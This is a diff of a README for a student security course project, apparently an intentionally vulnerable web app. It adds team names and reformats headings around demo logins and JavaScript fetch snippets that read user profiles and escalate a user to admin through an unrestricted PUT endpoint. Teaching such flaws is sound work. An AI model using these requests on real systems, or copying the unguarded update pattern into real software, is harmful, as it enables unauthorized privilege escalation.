@@ -1,27 +1,30 @@
 # CS4403FinalProject
+- Ryan Nemeti
+- Nick Smith
+- Dexter Haehnichen
 
-### logins:
+### login info:
 admin / admin123
 alice / password
 bob / password
 
-### to run:
+### terminal commands to run:
 docker compose build
 docker compose up
 
-### to stop:
+### terminal commands to stop:
 docker compose down
 
 ## Commands to demonstrate vulnerability:
 
-## get profile information:
+### get profile information:
 fetch("/profile/{user}", {
   headers: {
     Authorization: `Bearer ${localStorage.getItem("token")}`
   }
 }).then(r => r.json()).then(console.log)
 
-## escalate admin privileges:
+### escalate admin privileges:
 fetch("/users/2", {
     method: "PUT",
     headers: {
@@ -38,6 +41,7 @@ fetch("/users/2", {
 .then(console.log);
 
 ## Vulnerability notes:
+
 This vulnerability works because the API accepts edits to all three database fields for the user, those being:
 - name
 - email
